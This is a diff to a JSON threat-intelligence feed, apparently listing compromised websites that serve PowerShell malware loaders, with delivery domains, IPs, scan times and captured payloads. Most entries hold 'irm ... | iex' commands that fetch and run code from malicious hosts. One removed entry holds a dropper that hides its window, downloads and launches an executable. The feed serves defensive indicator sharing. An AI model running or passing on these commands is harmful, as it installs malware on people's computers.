@@ -1,5 +1,123 @@
 [
   {
+    "UrlDomain": "www.studiolegaleassociatoimprota.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.104.49"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/dd8880d2401f428f",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933431",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=6c720afc26340f39e9f29e7b7f48d8581b0b5f3c1f4d4716&amp;_v=29933431",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/dd8880d2401f428f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/dd8880d2401f428f"
+    ],
+    "ReportId": "cmx2nkkjy0qcq0omlmn5k8etv",
+    "ScannedAt": "2026-11-30T02:32:30.298000+00:00"
+  },
+  {
+    "UrlDomain": "stonebrand.net",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94"
+    ],
+    "IP": [
+      "5.144.131.244"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94"
+    ],
+    "ReportId": "cmx2nbqms0q280omlzvxxmp4b",
+    "ScannedAt": "2026-11-30T02:25:38.267000+00:00"
+  },
+  {
+    "UrlDomain": "www.propresseservice.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d"
+    ],
+    "IP": [
+      "109.234.166.89"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d"
+    ],
+    "ReportId": "cmx2mnihl0p4z0omlgl218wae",
+    "ScannedAt": "2026-11-30T02:06:47.961000+00:00"
+  },
+  {
+    "UrlDomain": "advancedssj.online",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "63.250.43.128"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/2692d172ec75c73c",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933405",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&_v=29933405",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/2692d172ec75c73c'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/2692d172ec75c73c"
+    ],
+    "ReportId": "cmx2mma8a0p2h0omll83h9abf",
+    "ScannedAt": "2026-11-30T02:05:50.606000+00:00"
+  },
+  {
+    "UrlDomain": "interfilmnaron.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "213.133.99.243"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2mls8p0p1f0omlj19kd60s",
+    "ScannedAt": "2026-11-30T02:05:27.292000+00:00"
+  },
+  {
     "UrlDomain": "saechurch.org",
     "DeliveryUrl": [
       "codes-veri.beer",
@@ -5421,50 +5539,5 @@
     ],
     "ReportId": "cmwvkqpwc0f2d0nmlhlwvocin",
     "ScannedAt": "2026-11-25T03:38:55.024000+00:00"
-  },
-  {
-    "UrlDomain": "constelacioneselenaneira.es",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "172.67.200.243"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/41d88dcc57a5f96c",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29926231",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/41d88dcc57a5f96c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/41d88dcc57a5f96c"
-    ],
-    "ReportId": "cmwvictk00ep70nmlz5fj9rod",
-    "ScannedAt": "2026-11-25T02:32:07.384000+00:00"
-  },
-  {
-    "UrlDomain": "techiesbuzz.com",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "162.241.123.168"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwvic5jb0enp0nmlyqy9objn",
-    "ScannedAt": "2026-11-25T02:31:36.239000+00:00"
   }
 ]
